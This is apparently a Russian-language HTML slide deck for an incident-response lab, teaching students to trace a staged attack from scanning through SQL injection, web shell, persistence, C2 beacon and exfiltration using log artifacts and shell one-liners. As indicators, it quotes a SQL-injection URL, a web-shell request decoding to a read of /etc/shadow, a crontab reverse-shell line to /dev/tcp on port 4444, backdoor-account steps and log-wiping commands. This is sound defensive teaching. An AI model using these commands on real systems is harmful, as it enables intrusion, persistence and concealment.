@@ -1,0 +1,273 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<title>Lab 3. Многоэтапная атака: продвинутый разбор</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body {
+    background: #1e1e2e; color: #e6e6f0;
+    font-family: -apple-system, "Segoe UI", Roboto, sans-serif;
+    overflow: hidden;
+  }
+  .slide {
+    display: none; height: 100vh; padding: 5vh 7vw;
+    flex-direction: column; justify-content: center;
+  }
+  .slide.active { display: flex; }
+  h1 { font-size: 3rem; color: #89b4fa; margin-bottom: 1.8rem; }
+  h2 { font-size: 1.9rem; color: #89b4fa; margin-bottom: 1.2rem; }
+  p, li { font-size: 1.28rem; line-height: 1.5; }
+  ul { padding-left: 2rem; margin: 0.7rem 0; }
+  li { margin-bottom: 0.4rem; }
+  code, .code {
+    font-family: "SF Mono", Menlo, monospace;
+    background: #313244; color: #a6e3a1;
+    padding: 0.1em 0.4em; border-radius: 6px; font-size: 0.85em;
+  }
+  pre {
+    font-family: "SF Mono", Menlo, monospace;
+    background: #11111b; color: #a6e3a1; font-size: 1.05rem;
+    padding: 1rem 1.3rem; border-radius: 10px; margin: 0.8rem 0;
+    overflow-x: auto; line-height: 1.45;
+  }
+  pre .c { color: #6c7086; }
+  pre .k { color: #cba6f7; }
+  .hl { color: #f9e2af; font-weight: 600; }
+  .bad { color: #f38ba8; }
+  .ok { color: #a6e3a1; }
+  .flow { display: flex; align-items: center; gap: 0.7rem; margin: 1rem 0; flex-wrap: wrap; }
+  .box {
+    background: #313244; border: 2px solid #89b4fa; border-radius: 10px;
+    padding: 0.7rem 1.2rem; font-size: 1.1rem; text-align: center;
+  }
+  .box.small { font-size: 0.95rem; padding: 0.4rem 0.8rem; }
+  .arrow { color: #89b4fa; font-size: 1.6rem; }
+  .note { color: #a6adc8; font-size: 1.05rem; margin-top: 1rem; }
+  table { border-collapse: collapse; margin: 0.8rem 0; }
+  th, td { border: 1px solid #45475a; padding: 0.45rem 1rem; font-size: 1.05rem; text-align: left; }
+  th { background: #313244; color: #89b4fa; }
+  #counter { position: fixed; bottom: 2vh; right: 3vw; color: #6c7086; font-size: 1rem; }
+  #hint { position: fixed; bottom: 2vh; left: 3vw; color: #45475a; font-size: 0.95rem; }
+</style>
+</head>
+<body>
+
+<!-- ======================= ВВЕДЕНИЕ ======================= -->
+
+<section class="slide">
+  <h1>Лабораторная 3</h1>
+  <p>Многоэтапная атака: от сканера до эксфильтрации</p>
+  <p class="note">Расследование по полному набору артефактов: веб-логи, auth.log,
+  firewall, netstat, shell history</p>
+</section>
+
+<section class="slide">
+  <h2>Чем lab3 отличается от lab1–lab2</h2>
+  <table>
+    <tr><th>Раньше</th><th>Теперь</th></tr>
+    <tr><td>один-два лога</td><td><span class="hl">пять источников</span> артефактов</td></tr>
+    <tr><td>одна атака (брутфорс)</td><td>цепочка: скан → шелл → SSH → C2 → утечка</td></tr>
+    <tr><td>один атакующий IP</td><td>три IP с разными ролями + ложный след</td></tr>
+    <tr><td>команды даны почти все</td><td>корреляция и выводы — сами</td></tr>
+  </table>
+  <p class="note">Это уже не «найди IP в логе», а настоящее расследование инцидента.</p>
+</section>
+
+<section class="slide">
+  <h2>Сюжет данных (без спойлеров)</h2>
+  <div class="flow">
+    <div class="box small">веб-сканер</div><span class="arrow">→</span>
+    <div class="box small">SQLi</div><span class="arrow">→</span>
+    <div class="box small">веб-шелл</div><span class="arrow">→</span>
+    <div class="box small">SSH</div><span class="arrow">→</span>
+    <div class="box small">закрепление</div><span class="arrow">→</span>
+    <div class="box small">маяк C2</div><span class="arrow">→</span>
+    <div class="box small">эксфильтрация</div>
+  </div>
+  <ul>
+    <li>каждый этап оставляет след в <span class="hl">своём</span> источнике</li>
+    <li>ваша задача — собрать цепочку и доказать каждое звено командой</li>
+    <li>есть «громкий» атакующий-отвлекалка: не перепутайте его с настоящим</li>
+  </ul>
+</section>
+
+<!-- ======================= ТЕМЫ ======================= -->
+
+<section class="slide">
+  <h2>1. Ротированные логи (task01)</h2>
+  <pre>access.log        <span class="c"># сегодня</span>
+access.log.1      <span class="c"># вчера</span>
+access.log.2.gz   <span class="c"># позавчера, сжат</span></pre>
+  <ul>
+    <li>logrotate режет логи на части — анализировать надо <span class="hl">всю цепочку</span></li>
+    <li>сжатый лог читаем без распаковки: <code>gzcat access.log.2.gz</code></li>
+    <li>группа команд с общим выводом: <code>{ cat a b; gzcat c.gz; } | awk ...</code></li>
+  </ul>
+  <p class="note">macOS: системный <code>zcat</code> ищет суффикс .Z — используйте <code>gzcat</code>.</p>
+</section>
+
+<section class="slide">
+  <h2>2. Детект SQL-инъекции (task02)</h2>
+  <pre>45.155.204.13 ... "GET /login.php?id=-1%20UNION%20SELECT%201,user(),3" 200 ...</pre>
+  <ul>
+    <li>User-Agent <code>sqlmap/1.7.4</code> — сканер палится сам</li>
+    <li>сигнатуры в URL: <code>UNION SELECT</code>, <code>%27</code> (= кавычка '),
+        <code>information_schema</code></li>
+    <li>декодируем атаку в читаемый вид: <code>sed 's/%20/ /g'</code></li>
+  </ul>
+  <p>Вывод защитника: серия ответов <span class="bad">500</span> после «кавычки» —
+  приложение уязвимо, запросы проходят в БД.</p>
+</section>
+
+<section class="slide">
+  <h2>3. Веб-шелл и base64 (task03)</h2>
+  <pre>"GET /uploads/shell.php?cmd=<span class="hl">Y2F0IC9ldGMvc2hhZG93</span>" 200 ...</pre>
+  <ul>
+    <li>шелл принимает команды в параметре <code>cmd</code>, закодированные в base64</li>
+    <li>извлекаем: <code>grep -oE 'cmd=[A-Za-z0-9+/=]+'</code></li>
+    <li>декодируем потоком:
+        <code>sed 's/cmd=//' | while read c; do echo "$c" | base64 -d; echo; done</code></li>
+  </ul>
+  <p class="note">Base64 — не шифрование, а «упаковка»: обфускация снимается одной командой.</p>
+</section>
+
+<section class="slide">
+  <h2>4. Маяк C2 в firewall.log (task04)</h2>
+  <pre>Nov 21 00:15:35 fw kernel: ... DST=203.0.113.50 ... DPT=<span class="bad">4444</span> LEN=232
+Nov 21 00:16:35 fw kernel: ... DST=203.0.113.50 ... DPT=4444 LEN=201</pre>
+  <ul>
+    <li>4444 — классический порт reverse shell / Metasploit</li>
+    <li>признак C2 — <span class="hl">метроном</span>: соединения через равные интервалы (~60 с)</li>
+    <li>считаем интервалы в awk: время → секунды → разница с предыдущей строкой</li>
+    <li>человек так не работает — работает автоматика</li>
+  </ul>
+</section>
+
+<section class="slide">
+  <h2>5. Эксфильтрация (task05)</h2>
+  <ul>
+    <li>после маяка — пакеты на порт 8080 с <span class="bad">большими LEN</span>:
+        десятки килобайт против сотен байтов у маяка</li>
+    <li>суммируем объём: <code>grep -oE 'LEN=[0-9]+' | cut -d= -f2 | awk '{s+=$1} END {print s}'</code></li>
+    <li>netstat связывает соединение с процессом: <code>5123/bash</code> —
+        голый bash с исходящим соединением — не норма</li>
+    <li>TIME_WAIT на 8080 = передача уже завершилась</li>
+  </ul>
+  <p class="note">Ответ на вопрос «что украли и сколько» — обязательная часть отчёта об инциденте.</p>
+</section>
+
+<section class="slide">
+  <h2>6. Закрепление: shell_history (task06)</h2>
+  <table>
+    <tr><th>Строка истории</th><th>Механизм persistence</th></tr>
+    <tr><td>useradd support + chpasswd</td><td>новый пользователь с известным паролем</td></tr>
+    <tr><td>usermod -aG sudo support</td><td>права sudo</td></tr>
+    <tr><td>tee /root/.ssh/authorized_keys</td><td>вход под root без пароля</td></tr>
+    <tr><td>crontab */5 ... /dev/tcp/203.0.113.50/4444</td><td>маяк-возврат каждые 5 минут</td></tr>
+  </table>
+  <p>Плюс обфускация: команда в base64, строки с пробелом впереди
+  (<code>HISTCONTROL=ignorespace</code>), <code>sed -i</code> по auth.log, <code>history -c</code>.</p>
+</section>
+
+<section class="slide">
+  <h2>7. Корреляция источников (task07)</h2>
+  <p>Главный навык расследования: три формата времени — в одну хронологию.</p>
+  <pre>syslog:  Nov 20 23:47:03 ...
+apache:  [20/Nov/2026:23:47:03 +0300]   <span class="c"># несортируемо вместе!</span></pre>
+  <pre>awk '{ gsub(/\[|\]/,""); split($4,a,/[\/:]/);
+       printf "Nov %s %s:%s:%s %s\n",a[1],a[4],a[5],a[6],$0 }' access.log</pre>
+  <ul>
+    <li>нормализуем apache-дату в syslog-вид → сортируем всё вместе</li>
+    <li>таймлайн отвечает: что было <span class="hl">сначала</span>, что <span class="hl">после</span>,
+        сколько времени занял каждый этап</li>
+  </ul>
+</section>
+
+<section class="slide">
+  <h2>8. Финальное расследование (task08)</h2>
+  <p>Вводные как в SOC: «сервер вёл себя странно, разберитесь». 45 минут.</p>
+  <ul>
+    <li>идите по kill chain: разведка → эксплуатация → SSH → persistence → C2 → эксфильтрация</li>
+    <li>каждое звено — с командой-доказательством</li>
+    <li>разведите IP по ролям: сканер, SSH, C2 — и <span class="bad">шумовой брутфорс</span>,
+        который не взломал ничего</li>
+    <li>финал — меры реагирования в порядке приоритета</li>
+  </ul>
+</section>
+
+<!-- ======================= ИНДИКАТОРЫ И ОРГ ======================= -->
+
+<section class="slide">
+  <h2>Индикаторы lab3 — шпаргалка</h2>
+  <table>
+    <tr><th>След</th><th>Вывод</th></tr>
+    <tr><td>UA sqlmap + UNION в URL</td><td>SQL-инъекция</td></tr>
+    <tr><td>POST /upload.php, затем GET shell.php</td><td>веб-шелл</td></tr>
+    <tr><td>UA curl к «странице» сайта</td><td>не браузер — скрипт/шелл</td></tr>
+    <tr><td>соединения ровно каждую минуту</td><td>C2-маяк</td></tr>
+    <tr><td>большие LEN наружу после маяка</td><td>эксфильтрация</td></tr>
+    <tr><td>bash с исходящим соединением в netstat</td><td>reverse shell</td></tr>
+    <tr><td>новый пользователь + sudo + ключ root</td><td>persistence</td></tr>
+  </table>
+</section>
+
+<section class="slide">
+  <h2>Карта lab3</h2>
+  <table>
+    <tr><th>Блок</th><th>Задания</th></tr>
+    <tr><td>Инструменты</td><td>01 ротация · 02 SQLi · 03 base64</td></tr>
+    <tr><td>Сеть</td><td>04 маяк · 05 эксфильтрация</td></tr>
+    <tr><td>Хост</td><td>06 persistence по history</td></tr>
+    <tr><td>Синтез</td><td>07 таймлайн · 08 финальный кейс</td></tr>
+  </table>
+  <p>Задания 1–7 снабжают доказательствами финал — не пропускайте их.</p>
+</section>
+
+<section class="slide">
+  <h2>Типовые ошибки (новые)</h2>
+  <table>
+    <tr><th>Симптом</th><th>Причина</th></tr>
+    <tr><td>zcat не находит файл (macOS)</td><td>нужен gzcat или zcat &lt; файл</td></tr>
+    <tr><td>base64 декодируется криво</td><td>cut -d= срезал padding — резать sed'ом</td></tr>
+    <tr><td>awk считает интервалы мусором</td><td>-F'[: ]' без «+» — пустые поля на двойных разделителях</td></tr>
+    <tr><td>«взломал 91.240.118.55»</td><td>у него 20 неудач и ни одного Accepted — ложный след</td></tr>
+  </table>
+</section>
+
+<section class="slide">
+  <h2>Итоги lab3</h2>
+  <ul>
+    <li>атака — это цепочка; каждый этап живёт в своём источнике логов</li>
+    <li>base64 и прочая «магия» атакующего снимается штатными командами</li>
+    <li>периодичность и размеры пакетов выдают автоматику лучше сигнатур</li>
+    <li>таймлайн из нескольких источников — скелет любого отчёта об инциденте</li>
+    <li>вывод без команды-доказательства — не вывод (по-прежнему)</li>
+  </ul>
+  <p class="note">Вопросы?</p>
+</section>
+
+<div id="counter"></div>
+<div id="hint">← → — навигация</div>
+
+<script>
+  const slides = document.querySelectorAll('.slide');
+  let cur = 0;
+  const counter = document.getElementById('counter');
+  function show(i) {
+    cur = Math.max(0, Math.min(i, slides.length - 1));
+    slides.forEach((s, n) => s.classList.toggle('active', n === cur));
+    counter.textContent = (cur + 1) + ' / ' + slides.length;
+    location.hash = cur;
+  }
+  document.addEventListener('keydown', e => {
+    if (['ArrowRight', ' ', 'PageDown'].includes(e.key)) show(cur + 1);
+    if (['ArrowLeft', 'PageUp'].includes(e.key)) show(cur - 1);
+    if (e.key === 'Home') show(0);
+    if (e.key === 'End') show(slides.length - 1);
+  });
+  document.addEventListener('click', () => show(cur + 1));
+  show(parseInt(location.hash.slice(1)) || 0);
+</script>
+</body>
+</html>
